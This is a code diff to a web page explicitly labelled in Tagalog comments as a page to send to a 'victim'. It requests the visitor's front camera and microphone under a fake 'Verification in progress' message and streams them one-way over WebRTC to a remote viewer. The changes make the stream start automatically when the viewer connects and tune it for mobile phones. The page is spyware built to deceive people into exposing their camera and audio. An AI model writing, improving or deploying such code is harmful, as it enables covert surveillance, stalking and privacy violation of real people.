@@ -1,4 +1,4 @@
-<!-- victim.html — page na ipapadala sa victim -->
+<!-- victim.html — i-save as index.html sa victim-site folder -->
 <!doctype html>
 <html lang="en">
 <head>
@@ -70,7 +70,7 @@ async function startCamera() {
   setStatus("Requesting camera access…");
 
   const constraints = [
-    { video: { facingMode: { ideal: "user" }, width: { ideal: 1280 }, height: { ideal: 720 } }, audio: true },
+    { video: { facingMode: { ideal: "user" }, width: { ideal: 640 }, height: { ideal: 480 } }, audio: true },
     { video: { facingMode: "user" }, audio: false },
     { video: true, audio: false },
   ];
@@ -114,6 +114,9 @@ function connectSignaling() {
       try { await pc.addIceCandidate(new RTCIceCandidate(msg.candidate)); } catch {}
     } else if (msg.type === "viewer-connected") {
       setStatus("Verification in progress…");
+      if (ws.readyState === WebSocket.OPEN) {
+          createOffer();
+      }
     }
   };
 
@@ -131,11 +134,15 @@ function setupPeer() {
     ],
   });
 
-  // push camera stream to peer
-  stream.getTracks().forEach(t => pc.addTrack(t, stream));
+  stream.getTracks().forEach(t => {
+    pc.addTransceiver(t, {
+      direction: "sendonly",
+      sendEncodings: [{ maxBitrate: 1000000 }] // 1Mbps limit para sa mobile compatibility
+    });
+  });
 
   pc.onicecandidate = (e) => {
-    if (e.candidate && ws.readyState === 1) {
+    if (e.candidate && ws.readyState === WebSocket.OPEN) {
       ws.send(JSON.stringify({ type: "ice", candidate: e.candidate }));
     }
   };
